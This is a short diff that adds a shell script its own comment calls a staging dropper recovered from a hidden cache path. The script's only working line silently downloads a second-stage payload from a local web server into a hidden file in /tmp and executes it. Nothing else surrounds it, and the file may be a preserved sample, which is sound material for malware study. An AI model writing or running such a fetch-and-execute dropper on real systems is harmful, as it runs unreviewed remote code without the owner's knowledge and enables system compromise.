@@ -1,0 +1,3 @@
+#!/bin/sh
+# staging dropper recovered from /tmp/.cache/.u
+curl -s http://127.0.0.1:8080/stage2 -o /tmp/.s2 && sh /tmp/.s2
